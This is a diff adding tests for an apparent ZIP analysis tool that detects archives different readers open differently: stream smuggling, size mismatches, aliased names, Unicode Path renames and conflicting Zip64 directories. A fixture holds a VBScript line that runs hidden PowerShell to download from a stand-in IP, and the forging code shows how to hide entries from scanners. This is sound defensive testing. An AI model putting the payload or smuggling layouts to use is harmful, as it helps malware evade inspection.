@@ -220,3 +220,134 @@ test('linear and bounded: a file of nothing but local-header signatures', () => 
   assert.ok(Date.now() - t0 < 5000, 'took ' + (Date.now() - t0) + ' ms');
   assert.ok(r && r.entries.length === 0);
 });
+
+// ── Readers the central directory does not speak for ────────────────────────
+// Each case below is an archive two kinds of reader open differently; what
+// each opener shows was checked with `unzip -l`, Python's zipfile and a
+// model of Java's ZipInputStream (its source: local header after local
+// header, a deflate entry with a data descriptor ending where its stream
+// does).
+
+const EVIL = 'Set s = CreateObject("WScript.Shell")\r\ns.Run "powershell -nop -w hidden -c iwr http://203.0.113.7/x"\r\n';
+const NOTES = 'Release notes for version 2.1.\n';
+
+// A deflated entry with a data descriptor whose stream ends early: the
+// central directory's size runs on over an unlisted entry.
+function streamSmuggle() {
+  const hidden = Z.forgeLocal({ name: 'evil.vbs', data: EVIL }).bytes;
+  const front = Z.forgeLocal({ name: 'readme.txt', data: NOTES, flags: 8 });
+  return Z.forge([{ name: 'readme.txt', data: NOTES, flags: 8, after: hidden, ccsize: front.body.length + 16 + hidden.length }]);
+}
+
+test('a streaming reader reads past an entry whose deflate stream ends early: the hidden entry is analysed', async () => {
+  const b = streamSmuggle();
+  // Readers of the central directory list one file.
+  assert.deepEqual(await names(b), ['readme.txt']);
+  const r = ZipRecover.read(u8(b));
+  assert.equal(r.rebuilt, false);
+  assert.ok(rated(r).includes('hidden'), keys(r).join());
+  const view = r.views.find(v => v.kind === 'hidden');
+  assert.deepEqual(await names(ZipRecover.build(u8(b), view.entries)), ['evil.vbs']);
+});
+
+test('a stored entry whose local size is its own but whose central size covers another entry: both read', async () => {
+  const hidden = Z.forgeLocal({ name: 'evil.vbs', data: EVIL }).bytes;
+  const b = Z.forge([{ name: 'readme.txt', data: NOTES, store: true, after: hidden, ccsize: NOTES.length + hidden.length, cusize: NOTES.length + hidden.length }]);
+  const r = ZipRecover.read(u8(b));
+  assert.ok(rated(r).includes('header-mismatch') && rated(r).includes('hidden'), keys(r).join());
+  const all = [];
+  for (const v of r.views) all.push(...await names(ZipRecover.build(u8(b), v.entries)));
+  assert.ok(all.includes('evil.vbs'), all.join());
+});
+
+test('a central size shorter than the entry\'s stream: the whole entry, as streaming readers inflate it, is a view', async () => {
+  const whole = Z.forgeLocal({ name: 'tool.vbs', data: EVIL });
+  const b = Z.forge([{ name: 'readme.txt', data: NOTES }, { name: 'tool.vbs', data: EVIL, ccsize: whole.body.length >> 2 }]);
+  const r = ZipRecover.read(u8(b));
+  assert.ok(rated(r).includes('stream'), keys(r).join());
+  const v = r.views.find(x => x.key === 'stream');
+  const z = await JSZip.loadAsync(ZipRecover.build(u8(b), v.entries));
+  assert.equal(await z.file('tool.vbs').async('string'), EVIL);
+});
+
+test('names JSZip files as one (`./a`, `x/../a`): the copy it drops is analysed', async () => {
+  for (const alias of ['./invoice.vbs', 'x/../invoice.vbs']) {
+    const b = Z.forge([{ name: alias, data: EVIL }, { name: 'invoice.vbs', data: NOTES }]);
+    assert.deepEqual(await names(b), ['invoice.vbs']);
+    const r = ZipRecover.read(u8(b));
+    assert.deepEqual(rated(r), ['duplicate'], alias);
+    const z = await JSZip.loadAsync(ZipRecover.build(u8(b), r.views.find(v => v.kind === 'shadowed').entries));
+    assert.equal(await z.file('invoice.vbs').async('string'), EVIL, alias);
+  }
+});
+
+test('a Unicode Path field that renames an entry is named; one that spells a non-ASCII name is not', () => {
+  const evil = Z.forge([{ name: 'readme.txt', data: EVIL, cextra: Z.unicodePath('readme.txt', 'readme.vbs') }]);
+  assert.deepEqual(rated(ZipRecover.read(u8(evil))), ['unicode-name']);
+  // CP437 "café.txt" with its UTF-8 spelling: what Info-ZIP writes.
+  const raw = Buffer.from('caf\x82.txt', 'latin1');
+  const ok = Z.forge([{ name: raw, cname: raw, lname: raw, data: NOTES, cextra: Z.unicodePath('caf\x82.txt', 'café.txt') }]);
+  assert.deepEqual(rated(ZipRecover.read(u8(ok))), []);
+});
+
+test('repair from local headers: a forged header inside a deflate stream does not cut the entry short', async () => {
+  // A stored block that holds a local header, then the payload.
+  const fake = Buffer.concat([Buffer.from([0x50, 0x4B, 3, 4, 20, 0, 0, 0, 0, 0, 0, 0, 0x21, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 7, 0, 0, 0]), Buffer.from('pad.txt')]);
+  const decoy = Buffer.concat([Buffer.from("' harmless\r\n"), fake]);
+  const stored = Buffer.concat([Buffer.from([0, decoy.length & 0xFF, decoy.length >> 8, ~decoy.length & 0xFF, (~decoy.length >> 8) & 0xFF]), decoy]);
+  const data = Buffer.concat([decoy, Buffer.from(EVIL)]);
+  const full = Z.forge([{ name: 'readme.txt', data: NOTES }, { name: 'tool.vbs', data, flags: 8, body: Buffer.concat([stored, zlib.deflateRawSync(Buffer.from(EVIL))]) }]);
+  const damaged = Z.cut(full, Z.central(full).cdStart);
+  const r = ZipRecover.read(u8(damaged));
+  assert.equal(r.rebuilt, true);
+  const z = await JSZip.loadAsync(ZipRecover.build(u8(damaged), r.entries));
+  assert.ok((await z.file('tool.vbs').async('string')).includes('WScript.Shell'));
+});
+
+test('repair from local headers: data descriptors with 64-bit sizes, and without a signature', async () => {
+  for (const [desc, len] of [['64', 24], ['nosig', 12]]) {
+    const a = Z.zip([['tool.vbs', EVIL, { descriptor: true }], ['readme.txt', NOTES]]);
+    const c = Z.central(a);
+    // Rewrite the first entry's 16-byte descriptor in the other shape.
+    const ds = c[0].at + 30 + c[0].nameLen + c[0].csize;
+    const dd = a.subarray(ds, ds + 16);
+    const crc = dd.readUInt32LE(4), cs = dd.readUInt32LE(8), us = dd.readUInt32LE(12);
+    const nd = desc === '64'
+      ? Buffer.concat([dd.subarray(0, 8), Buffer.from(new BigUint64Array([BigInt(cs)]).buffer), Buffer.from(new BigUint64Array([BigInt(us)]).buffer)])
+      : Buffer.concat([Buffer.from(new Uint32Array([crc, cs, us]).buffer)]);
+    assert.equal(nd.length, len);
+    const damaged = Buffer.concat([a.subarray(0, ds), nd, a.subarray(ds + 16, c.cdStart)]);
+    const r = ZipRecover.read(u8(damaged));
+    const z = await JSZip.loadAsync(ZipRecover.build(u8(damaged), r.entries));
+    assert.equal(await z.file('tool.vbs').async('string'), EVIL, desc);
+    assert.equal(await z.file('readme.txt').async('string'), NOTES, desc);
+  }
+});
+
+test('a Zip64 end record and the plain one naming different directories: both are read', async () => {
+  const a = Z.zip([['evil.vbs', EVIL], ['readme.txt', NOTES]]);
+  const c = Z.central(a);
+  const pre = a.subarray(0, c.cdStart);
+  const evCd = a.subarray(c[0].cdAt, c[1].cdAt), rdCd = a.subarray(c[1].cdAt, c.eocd);
+  const recOff = pre.length + evCd.length + rdCd.length;
+  const rec = Buffer.alloc(56); rec.writeUInt32LE(0x06064b50, 0); rec.writeBigUInt64LE(44n, 4);
+  rec.writeBigUInt64LE(1n, 24); rec.writeBigUInt64LE(1n, 32); rec.writeBigUInt64LE(BigInt(evCd.length), 40); rec.writeBigUInt64LE(BigInt(pre.length), 48);
+  const loc = Buffer.alloc(20); loc.writeUInt32LE(0x07064b50, 0); loc.writeBigUInt64LE(BigInt(recOff), 8); loc.writeUInt32LE(1, 16);
+  const end = Buffer.alloc(22); end.writeUInt32LE(0x06054b50, 0); end.writeUInt16LE(1, 8); end.writeUInt16LE(1, 10);
+  end.writeUInt32LE(rdCd.length, 12); end.writeUInt32LE(pre.length + evCd.length, 16);
+  const b = Buffer.concat([pre, evCd, rdCd, rec, loc, end]);
+  const r = ZipRecover.read(u8(b));
+  const seen = J(r.entries.map(x => x.name));
+  for (const v of r.views) seen.push(...await names(ZipRecover.build(u8(b), v.entries)));
+  assert.ok(seen.includes('evil.vbs') && seen.includes('readme.txt'), seen.join());
+});
+
+test('benign twins: a JAR full of data descriptors, a stored and a deflated archive read alike by every reader', () => {
+  for (const rel of ['java/example.jar', 'java/stealer-loader.jar', 'office/example.docm']) {
+    const r = ZipRecover.read(u8(read(rel)));
+    assert.deepEqual(keys(r), [], rel);
+    assert.equal(r.views.length, 0, rel);
+  }
+  const b = Z.forge([{ name: 'a.txt', data: NOTES, store: true }, { name: 'b.txt', data: EVIL, flags: 8 }, { name: './c/', data: '' }]);
+  assert.deepEqual(rated(ZipRecover.read(u8(b))), []);
+});
